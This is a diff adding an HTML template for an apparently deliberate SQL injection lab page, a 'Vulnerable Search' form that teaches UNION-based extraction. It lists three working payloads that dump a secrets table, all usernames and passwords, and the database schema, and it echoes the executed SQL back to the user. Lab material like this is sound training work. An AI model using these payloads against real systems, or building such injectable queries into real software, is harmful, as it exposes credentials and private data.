@@ -1,0 +1,58 @@
+{% extends "base.html" %}
+{% block title %}Vulnerable Search{% endblock %}
+{% block content %}
+
+<div class="page-header">
+  <h1>Vulnerable Search <span class="badge-vuln">Attack 2 — UNION Extraction</span></h1>
+  <h2>A product search query that can reach ANY table in the database</h2>
+</div>
+
+<div class="hint">
+  <h4>🎯 Attack payloads to try</h4>
+  <p style="margin-bottom:.5rem; font-size:.85rem; color:#fef3c7">Search keyword field:</p>
+  <p style="margin-bottom:.4rem"><code>x' UNION SELECT label, value FROM secret_data--</code><br>
+     <span style="font-size:.78rem; color:#d97706">→ dumps entire secret_data table via the product search</span></p>
+  <p style="margin-bottom:.4rem"><code>x' UNION SELECT username, password FROM users--</code><br>
+     <span style="font-size:.78rem; color:#d97706">→ dumps all usernames and passwords</span></p>
+  <p style="margin-bottom:.4rem"><code>x' UNION SELECT name, sql FROM sqlite_master--</code><br>
+     <span style="font-size:.78rem; color:#d97706">→ reveals the full database schema (table names, column names)</span></p>
+</div>
+
+<div class="card">
+  <h3>Product search</h3>
+  <form method="POST">
+    <div class="form-group">
+      <label>Search keyword</label>
+      <input type="text" name="keyword" placeholder="Try: x' UNION SELECT label, value FROM secret_data--" value="{{ request.form.get('keyword','') }}" style="font-family:'Courier New'; font-size:.85rem">
+    </div>
+    <button type="submit">Search</button>
+  </form>
+</div>
+
+{% if sql %}
+<div class="card">
+  <h3>SQL executed</h3>
+  <div class="sql-box">{{ sql }}</div>
+</div>
+{% endif %}
+
+{% if error %}
+<div class="result-fail">✗ {{ error }}</div>
+{% elif rows %}
+<div class="card">
+  <h3>Results — {{ rows|length }} row(s) returned</h3>
+  <table>
+    <tr><th>Column 1</th><th>Column 2</th></tr>
+    {% for row in rows %}
+    <tr><td>{{ row.name if row.name is defined else row[0] }}</td><td>{{ row.price if row.price is defined else row[1] }}</td></tr>
+    {% endfor %}
+  </table>
+  {% if rows|length > 4 %}
+  <div style="margin-top:.8rem; font-size:.82rem; color:var(--accent)">
+    ⚠ More rows than products exist — injected data from another table is visible above.
+  </div>
+  {% endif %}
+</div>
+{% endif %}
+
+{% endblock %}
